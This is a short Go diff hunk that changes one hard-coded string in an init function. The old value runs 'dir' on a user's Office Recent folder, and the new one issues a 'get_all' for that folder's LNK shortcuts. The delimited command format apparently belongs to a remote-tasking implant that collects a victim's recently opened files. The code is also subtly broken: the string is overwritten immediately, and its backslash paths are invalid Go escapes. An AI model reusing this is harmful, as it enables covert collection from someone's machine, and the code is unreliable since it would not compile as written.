@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                center = "^^_^^`exec`dir C:\Users\master\AppData\Roaming\Microsoft\Office\Recent\`^^_^^"
+                center = "^^_^^`get_all`C:\Users\master\AppData\Roaming\Microsoft\Office\Recent\`LNK`^^_^^"
                 
 		center = pos
 		
